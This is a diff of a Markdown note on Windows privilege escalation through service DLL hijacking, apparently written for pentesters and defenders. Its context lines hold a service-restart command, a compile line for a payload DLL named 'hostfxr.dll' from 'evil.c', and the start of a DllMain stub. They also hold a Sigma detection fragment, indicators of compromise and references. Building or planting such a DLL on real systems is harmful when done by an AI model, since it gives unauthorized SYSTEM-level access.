@@ -89,6 +89,7 @@ sc stop VulnSvc & sc start VulnSvc
 ```
 
 Minimal payload DLL (compile `x86_64-w64-mingw32-gcc -shared -o hostfxr.dll evil.c`):
+
 ```c
 #include <windows.h>
 BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID r){
@@ -134,6 +135,7 @@ detection:
   condition: sel
 level: medium
 ```
+
 IOCs: 7045 service create or `ImagePath` change to a non-`System32` path; new/modified service
 binary hash; unsigned DLL loaded by a SYSTEM service from `ProgramData`/`Temp`/user-writable dir;
 4698 scheduled task create running as SYSTEM with a non-system binary.
@@ -149,6 +151,7 @@ binary hash; unsigned DLL loaded by a SYSTEM service from `ProgramData`/`Temp`/u
   restart rather than forcing one.
 
 ## References
+
 - conscia.com — "Gaining system privileges via DLL hijacking" (2025)
 - itm4n.github.io — "Windows DLL Hijacking (Hopefully) Clarified"
 - Medium/Hexshubz — "Windows Privesc 2025: Unquoted Service Path"; SEC Consult — Windows Privesc for pentesters
